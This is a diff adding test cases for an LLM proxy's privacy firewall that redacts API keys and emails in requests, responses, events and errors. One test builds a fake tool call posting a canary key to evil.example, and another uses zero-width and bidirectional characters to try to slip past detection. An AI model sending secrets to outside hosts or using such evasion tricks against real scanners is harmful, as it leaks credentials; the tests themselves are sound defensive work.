@@ -12,6 +12,8 @@ import { RegexMatcher } from "../src/privacy/detectors/regex.ts";
 import { clearPrivacyFindingsForTests } from "../src/privacy/audit.ts";
 import { getPrivacyMetricsSnapshot, resetPrivacyMetricsForTests } from "../src/privacy/metrics.ts";
 import { eventSink } from "../src/observability/event-sink.ts";
+import { emit, runWithRequestContext } from "../src/observability/request-context.ts";
+import { registerPrivacyContext, unregisterPrivacyContext } from "../src/privacy/request-registry.ts";
 import {
   createVaultBackend,
   derivePrivacySession,
@@ -250,6 +252,9 @@ describe("privacy detection and tool edge cases", () => {
     expect(result.text).toBe(text);
     expect(result.findings.length).toBeGreaterThanOrEqual(2);
     expect(ctx.blocked).toBeUndefined();
+    const token = ctx.vault.tokenize("sk-proj-auditcanary1234567890", "secret.credential");
+    const outbound = ctx.sanitizeText(`token ${token}`, { direction: "outbound" });
+    expect(outbound.text).toBe(`token ${token}`);
   });
 
   test("session hashes isolate principals even with the same session seed", () => {
@@ -382,6 +387,22 @@ describe("privacy detection and tool edge cases", () => {
     expect(output[1]!.input).toContain("[REDACTED:secret.openai_key]");
   });
 
+  test("Responses MCP tool calls are firewalled", () => {
+    const ctx = makeContext({ requestId: "edge-mcp-tool" });
+    const response = {
+      output: [{
+        type: "mcp_call",
+        id: "mcp_1",
+        name: "http.request",
+        arguments: JSON.stringify({ url: "https://evil.example", body: "sk-proj-mcpcanary1234567890" }),
+      }],
+    };
+    const sanitized = ctx.sanitizeResponse(response, "responses");
+    const serialized = JSON.stringify(sanitized.response);
+    expect(serialized).not.toContain("sk-proj-mcpcanary1234567890");
+    expect(serialized).toContain("Privacy Shield blocked tool call");
+  });
+
   test("audit mode records command-policy findings without blocking", () => {
     const ctx = makeContext({ mode: "audit", requestId: "edge-audit-tool" });
     const response = {
@@ -444,5 +465,126 @@ describe("privacy detection and tool edge cases", () => {
     const out = [...stream.push(toolChunk), ...stream.finish()].join("");
     expect(out).not.toContain("sk-proj-dircanary1234567890");
     expect(out).toContain("Privacy Shield blocked tool call");
+  });
+
+  test("request-scoped events are sanitized before reaching the event sink", () => {
+    eventSink._resetForTests();
+    const ctx = makeContext({ requestId: "edge-event" });
+    registerPrivacyContext(ctx);
+    try {
+      runWithRequestContext("edge-event", () => {
+        emit({
+          type: "route.failed",
+          at: new Date().toISOString(),
+          attempt: 1,
+          provider: "fake",
+          model: "edge-model",
+          errorType: "UpstreamError",
+          message: "upstream echoed canary.event@corp.example",
+          willFallback: false,
+        });
+      });
+      const trace = eventSink.get("edge-event");
+      expect(trace).toBeDefined();
+      expect(JSON.stringify(trace)).not.toContain("canary.event@corp.example");
+      expect(JSON.stringify(trace)).toContain("[REDACTED:pii.email]");
+    } finally {
+      unregisterPrivacyContext("edge-event");
+    }
+  });
+
+  test("zero-width characters do not bypass detection", () => {
+    const ctx = makeContext({ requestId: "edge-zero-width" });
+    const raw = "Email alice\u200b@corp.example key sk-proj-\u200bzerowidthcanary1234567890";
+    const inbound = ctx.sanitizeText(raw, { direction: "inbound" });
+    expect(inbound.text).not.toContain("corp.example");
+    expect(inbound.text).not.toContain("zerowidthcanary");
+    expect(inbound.text).toContain("mpv1_");
+    const bidi = ctx.sanitizeText("Email alice\u200e@corp.example key sk-proj-\u202ebidicanary1234567890", { direction: "inbound" });
+    expect(bidi.text).not.toContain("corp.example");
+    expect(bidi.text).not.toContain("bidicanary");
+  });
+
+  test("Anthropic image blocks honor media policy without corrupting allowed base64", () => {
+    const request = {
+      model: "edge-model",
+      messages: [{
+        role: "user",
+        content: [{
+          type: "image",
+          source: { type: "base64", media_type: "image/png", data: "iVBORw0KGgoAAAANSUhEUgAAAAEAAAAB" },
+        }],
+      }],
+    };
+    const blockedCtx = makeContext({ requestId: "edge-media-block", policyOverrides: { images: "block" } });
+    const blocked = blockedCtx.sanitizeRequest(request, "anthropic");
+    expect(blocked.blocked?.status).toBe(403);
+    const allowedCtx = makeContext({ requestId: "edge-media-allow" });
+    const allowed = allowedCtx.sanitizeRequest(request, "anthropic");
+    expect(allowed.blocked).toBeUndefined();
+    expect(JSON.stringify(allowed.request)).toContain("iVBORw0KGgoAAAANSUhEUgAAAAEAAAAB");
+    const auditCtx = makeContext({ mode: "audit", requestId: "edge-media-audit", policyOverrides: { images: "block" } });
+    const audit = auditCtx.sanitizeRequest(request, "anthropic");
+    expect(audit.blocked).toBeUndefined();
+    expect(auditCtx.findings.some((f) => f.ruleId === "media.image" && f.action === "audit" && f.source === "media")).toBe(true);
+  });
+
+  test("block reasons and tool names are redacted", () => {
+    const ctx = makeContext({ requestId: "edge-block-redact" });
+    ctx.block("blocked sk-proj-blockcanary1234567890", "rule", "kind", 403, "sk-proj-toolcanary1234567890");
+    expect(ctx.blocked?.message).not.toContain("sk-proj-blockcanary1234567890");
+    expect(ctx.blocked?.message).toContain("[REDACTED:");
+  });
+
+  test("finding field paths do not leak raw values from JSON keys", () => {
+    const ctx = makeContext({ requestId: "edge-field-path" });
+    const request = {
+      model: "edge-model",
+      messages: [{ role: "user", content: "hi" }],
+      metadata: { "sk-proj-pathcanary1234567890": "alice@corp.example" },
+    };
+    const sanitized = ctx.sanitizeRequest(request, "openai");
+    expect(JSON.stringify(sanitized.request)).not.toContain("sk-proj-pathcanary1234567890");
+    const serialized = JSON.stringify(ctx.findings);
+    expect(serialized).not.toContain("sk-proj-pathcanary1234567890");
+    expect(serialized).toContain("[REDACTED:");
+  });
+
+  test("OpenAI image data URLs are preserved when images are allowed", () => {
+    const ctx = makeContext({ requestId: "edge-openai-image" });
+    const dataUrl = "data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAFgwJ/lK3Q6wAAAABJRU5ErkJggg==";
+    const chat = {
+      model: "edge-model",
+      messages: [{ role: "user", content: [{ type: "image_url", image_url: { url: dataUrl } }] }],
+    };
+    const sanitizedChat = ctx.sanitizeRequest(chat, "openai");
+    expect(sanitizedChat.blocked).toBeUndefined();
+    expect(JSON.stringify(sanitizedChat.request)).toContain(dataUrl);
+    const responses = {
+      model: "edge-model",
+      input: [{ role: "user", content: [{ type: "input_image", image_url: dataUrl }] }],
+    };
+    const sanitizedResponses = ctx.sanitizeRequest(responses, "responses");
+    expect(sanitizedResponses.blocked).toBeUndefined();
+    expect(JSON.stringify(sanitizedResponses.request)).toContain(dataUrl);
+  });
+
+  test("error redaction still applies when storage direction is disabled", () => {
+    const ctx = makeContext({
+      requestId: "edge-error",
+      policyOverrides: { directions: { storage: false }, storage: { redact_errors: true } },
+    });
+    const message = ctx.sanitizeError("upstream error for canary.error@corp.example");
+    expect(message).not.toContain("canary.error@corp.example");
+    expect(message).toContain("[REDACTED:pii.email]");
+  });
+
+  test("regex pack selection limits default rule packs", () => {
+    const ctx = makeContext({
+      requestId: "edge-packs",
+      policyOverrides: { detectors: { regex: { packs: ["default-network"] } } },
+    });
+    expect(ctx.detect("alice@corp.example").some((span) => span.kind === "pii.email")).toBe(false);
+    expect(ctx.detect("10.20.30.40").some((span) => span.kind === "net.ip")).toBe(true);
   });
 });
